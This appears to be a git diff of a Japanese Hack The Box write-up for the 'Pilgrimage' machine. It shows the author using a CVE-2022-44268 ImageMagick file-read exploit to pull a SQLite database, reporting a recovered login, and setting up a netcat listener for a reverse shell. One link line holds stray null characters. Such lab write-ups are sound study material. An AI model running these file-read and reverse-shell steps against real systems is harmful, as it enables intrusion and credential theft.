@@ -211,9 +211,26 @@ sshd:x:105:65534::/run/sshd:/usr/sbin/nologin
 _laurel:x:998:998::/var/log/laurel:/bin/false
 ```
 
+login.phpをみると、
+/var/db/pilgrimage がDBのバイナリイメージみたいだ。
+このファイルの中身を取得してみる。
 
+```php
+  $db = new PDO('sqlite:/var/db/pilgrimage');                
+  $stmt = $db->prepare("SELECT * FROM users WHERE username = ? and password = ?");    
+  $stmt->execute(array($username,$password));    
+```
 
+再度、同じ方法で画像を作って、変換後の画像を解析する。
+```
+┌──(kali㉿kali)-[~/htb/pilgrimage/CVE-2022-44268]   
+└─$ cargo run "/var/db/pilgrimage" 
 
+┌──(kali㉿kali)-[~/htb/pilgrimage]
+└─$ identify -verbose conv_db.png 
+```
+
+emily/abigchonkyboi123 という組み合わせであることがわかった。
 
 ## Foothold
 ### Reverse shellを試してみる。
@@ -222,7 +239,7 @@ _laurel:x:998:998::/var/log/laurel:/bin/false
 //ローカルマシン
 $ nc -lnvp 8000
 ```
-[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
+[Reverse Shell Cheat She␀␀␀et](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
 
 
 ```text
